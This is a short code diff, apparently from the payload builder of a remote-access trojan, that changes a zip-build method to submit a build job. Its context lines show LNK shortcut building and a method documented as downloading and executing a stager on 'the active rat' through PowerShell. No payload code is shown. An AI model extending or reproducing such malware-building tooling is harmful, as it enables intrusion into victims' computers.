@@ -139,9 +139,7 @@ class BuildMixin:
         do_lnk(self._build_cfg())
 
     def _do_build_zip(self):
-        cfg = self._build_cfg()
-        build_all(cfg)
-        embed_in_zip(cfg)
+        self._submit_build("zip")
 
     def _do_build_deliver(self):
         """Download + execute stager on the active rat via PowerShell."""
